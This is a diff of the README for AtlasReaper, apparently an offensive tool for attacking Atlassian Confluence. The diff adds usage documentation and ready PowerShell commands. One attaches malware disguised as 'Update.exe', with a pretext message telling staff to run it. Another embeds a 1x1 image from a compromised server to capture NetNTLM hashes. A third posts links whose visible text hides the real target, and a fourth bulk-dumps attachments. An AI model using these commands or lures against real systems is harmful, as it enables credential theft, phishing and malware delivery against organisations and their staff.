@@ -81,13 +81,13 @@ AtlasReaper 1.0.0.0
 
 **Example**
 
-This example attaches `C:\Windows\Tasks\Malware.exe` to the page `2403824` and names the file `Update.exe`. The example will also @/mention the user with the `8930955` identifier, and adds the text (`-t/--text`) to provide context for the attachment.
+This example attaches `C:\Windows\Tasks\Malware.exe` to the page `57657264` and names the file `Update.exe`. The example will also @/mention the user with the `8930955` and adds the text (`-t/--text`) to provide context for the attachment.
 
 ```
 PS C:\> .\AtlasReaper.exe confluence attach `
     -f "C:\Windows\Tasks\Malware.exe" `
     -n Update.exe `
-    -p 2403824 `
+    -p 57657264 `
     --at 8930955 `
     -t "I'm attaching the updater we need to run on each system to bring all systems in the environment into compliance." `
     -u $URL `
@@ -95,6 +95,8 @@ PS C:\> .\AtlasReaper.exe confluence attach `
 ```
 
 ## Embed
+
+The embed subcommand is used to trigger NetNTLMv1/v2 authentication by embedding a 1x1 pixel image hosted on an attacker controlled server running a tool such as [Responder](https://github.com/lgandx/Responder) or [SharpWebServer](https://github.com/mgeeky/SharpWebServer).
 
 **Help**
 
@@ -124,16 +126,23 @@ AtlasReaper 1.0.0.0
 
 **Example**
 
+This example uses the embed subcommand to embed a 1x1 pixel image on the `57657264` page. In this example, a compromised server, `http://jenkins.stricklandpropane.corp`, is running a tool for negotiating NetNTLMv1/v2 authentication. When users browse to the Confluence page, their browser will attempt to load the image, and if Integrated Windows Authentication is enabled, the browser will automatically send the hash. It is possible to @/mention users and include a message.
+
 ```
 PS C:\> .\AtlasReaper.exe confluence embed `
-	-p 2403824
+	-p 57657264 `
 	-l "http://jenkins.stricklandpropane.corp/logo.jpeg `
-	-m "Is this page out of date?"
+	--at 8930955 `
+	-m "Is this page out of date?" `
 	-u $URL `
 	-c $COOKIE
 ```
 
 ## Link
+
+The link subcommand can be used to create a link on pages. It is possible to set the link text to a site that appears different from the actual href, to convince a user to go to a site they did not intend to. Optionally, you can @/mention users and include a message for context.
+
+>NOTE: If the link text looks like a url (e.g. it starts with http:// or https://), Confluence will display a warning to the user that they are actually going to a different site. This may be possible to bypass.
 
 **Help**
 
@@ -165,10 +174,26 @@ AtlasReaper 1.0.0.0
 
 **Example**
 
+In this example, a link is added to the `57657264`. The link text is `https://stricklandpropane.corp` which the user will see, they will actually be sent to `http://jenkins.stricklandpropane.corp/?redir=https://stricklandpropane.corp`. 
+
+The Jenkins server in this example has been compromised and is running [SharpWebServer](https://github.com/mgeeky/SharpWebServer) with the `redir` option. Using this option will first negotiate NetNTLMV1/v2 authentication, then redirect the user to the site specified in the `redir` URL parameter (`https://stricklandpropane.corp`). 
+
+Additionally, a user with the Id `8930955` is mentioned and a message is used with the `-m` flag.
+
 ```
+PS C:\> .\AtlasReaper.exe confluence link `
+	-p 57657264 `
+	-l http://jenkins.stricklandpropane.corp/?redir=https://stricklandpropane.corp `
+	-t https://stricklandpropane.corp `
+	--at 8930955 `
+	-m "Is this the correct link for here?" `
+	-u $URL `
+	-c $COOKIE `
 ```
 
 ## ListAttachments
+
+The listattachments subcommand can be used to list attachments with several options for filtering. Using the `--all-spaces` flag can generate a lot of requests. Using the `-i/--include` or `-x/-exclude` flags allow for include or excluding files based on file extension. For multiple extensions a comma-separated list can be used. 
 
 **Help**
 
@@ -204,14 +229,22 @@ AtlasReaper 1.0.0.0
 
 **Example**
 
+This example lists every attachment, excluding files with the png extension, for all spaces in the tenant and outputs the results to a file, `C:\Windows\Tasks\attachments.txt`. 
+
 ```
+PS C:\> .\AtlasReaper.exe confluence listattachments `
+	--all-spaces `
+	-x png `
+	-o "C:\Windows\Tasks\attachments.txt"
+	-u $URL `
+	-c $COOKIE
 ```
 
 ## ListPages
 
-To return pages from a given space or all spaces, use the `listpages` subcommand. The `-b/--body` switch will return a "readable" format of the page's contents. The `-a/--all` option can be used to dump all pages.
+To return pages from a given space or all spaces, use the `listpages` subcommand. The `-b/--body` switch will return a "readable" format of the page's contents. The `--all` option can be used to dump all pages.
 
-> **NOTE**: The all option will potentially need to make a lot of web requests as it tries to retrieve all of the pages. This can result in a large amount of data being returned, especially if used without `-s/--space` or with `-b/--body`
+> **NOTE**: The `--all` option will potentially need to make a lot of web requests as it tries to retrieve all of the pages. This can result in a large amount of data being returned, especially if used without `-s/--space` or with `-b/--body`
 
 **Help**
 
@@ -253,19 +286,19 @@ PS C:\> .\AtlasReaper.exe confluence listpages -u $URL -c $COOKIE -s 2403816 --a
 Authenticated as: Hank Hill
 Page Title: IT
 Updated   : 2023-06-21T00:01:38.450Z
-Page Id   : 2403821
+Page Id   : 57657261
 
 Page Title: Get the most out of your team space
 Updated   : 2023-06-21T00:01:38.365Z
-Page Id   : 2403823
+Page Id   : 57657262
 
 Page Title: IT change management
 Updated   : 2023-06-21T00:01:38.266Z
-Page Id   : 2403824
+Page Id   : 57657264
 
 Page Title: IT project poster
 Updated   : 2023-06-21T00:01:38.175Z
-Page Id   : 2403826
+Page Id   : 57657271
 ```
 
 Returning a specific page and it's body.
@@ -273,7 +306,7 @@ Returning a specific page and it's body.
 ```
 PS C:\> .\AtlasReaper.exe confluence listpages -u $URL -c $COOKIE -p 3408072 --body
 
-Authenticated as: Craig Wright
+Authenticated as: Hank Hill
 Page Title: IT
 Updated   : 2023-06-21T00:01:38.450Z
 Page Id   : 3408072
